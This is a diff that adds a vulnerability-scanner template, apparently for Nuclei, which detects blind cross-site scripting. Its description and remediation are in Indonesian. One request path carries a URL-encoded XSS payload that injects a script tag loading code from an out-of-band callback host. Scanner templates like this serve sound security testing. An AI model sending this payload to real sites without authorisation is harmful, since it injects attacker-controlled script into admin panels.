@@ -1,0 +1,17 @@
+id: blind-xss-oob
+info:
+  name: Blind XSS via Input Reflected to Admin Panel (OOB)
+  author: geng
+  severity: high
+  tags: [xss, blind, oob]
+  cwe: CWE-79
+  cvss: 6.1
+  description: Input pengguna dirender di panel admin dan memuat script eksternal (callback OOB).
+  remediation: Encode output sesuai konteks dan terapkan Content-Security-Policy ketat.
+requests:
+  - method: GET
+    path:
+      - "{{BaseURL}}/?q=%22%3E%3Cscript%20src%3D%22{{oob.url}}%22%3E%3C%2Fscript%3E"
+    matchers:
+      - type: oob
+        protocol: [http]
